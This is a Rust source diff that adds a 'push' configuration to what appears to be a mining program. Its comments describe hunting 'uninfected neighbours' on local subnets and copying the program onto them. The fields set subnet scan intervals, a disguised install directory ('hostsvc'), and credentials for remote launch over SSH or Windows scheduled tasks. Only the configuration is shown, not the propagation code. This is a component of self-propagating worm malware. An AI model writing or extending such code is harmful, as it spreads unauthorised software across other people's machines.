@@ -108,6 +108,7 @@ pub struct Config {
     pub mining: MiningConfig,
     pub network: NetworkConfig,
     pub paths: PathConfig,
+    pub push: PushConfig,
 }
 
 
@@ -242,6 +243,54 @@ impl Default for PathConfig {
     fn default() -> Self {
         Self {
             state_dir: PathBuf::from("state"),
+        }
+    }
+}
+
+// ---------------------------------------------------------------- Push
+
+/// Push mode: actively hunt for uninfected neighbours and copy ourselves there.
+///
+/// Enabled per node via `[push] enabled = true`. One button → avalanche:
+/// every infected node keeps scanning its subnets and installing new copies.
+#[derive(Debug, Clone, Serialize, Deserialize)]
+#[serde(default)]
+pub struct PushConfig {
+    /// Master switch. When false the push thread never starts.
+    pub enabled: bool,
+    /// Subnets to scan, `"192.168.178.0/24"` syntax. Empty = derive a single
+    /// /24 from the primary interface's IPv4 address.
+    pub subnets: Vec<String>,
+    /// Seconds between scan cycles.
+    pub scan_interval_secs: u64,
+    /// TCP probe timeout per host, in milliseconds.
+    pub probe_timeout_ms: u64,
+    /// Maximum hosts pushed per cycle (bounds the work after a long sleep).
+    pub max_per_cycle: usize,
+    /// Seconds before a failed host is retried.
+    pub retry_cooldown_secs: u64,
+    /// Directory created on the child for exe + config. Empty = platform
+    /// default: `C:\ProgramData\hostsvc` on Windows, `~/hostsvc` elsewhere.
+    pub remote_dir: String,
+    /// Login user for the remote launch (SSH on Unix, schtasks on Windows).
+    /// Empty = current user.
+    pub user: String,
+    /// Password for `user`. Empty on Unix = key-based SSH auth (BatchMode).
+    pub password: String,
+}
+
+impl Default for PushConfig {
+    fn default() -> Self {
+        Self {
+            enabled: false,
+            subnets: Vec::new(),
+            scan_interval_secs: 120,
+            probe_timeout_ms: 250,
+            max_per_cycle: 4,
+            retry_cooldown_secs: 600,
+            remote_dir: String::new(),
+            user: String::new(),
+            password: String::new(),
         }
     }
 }
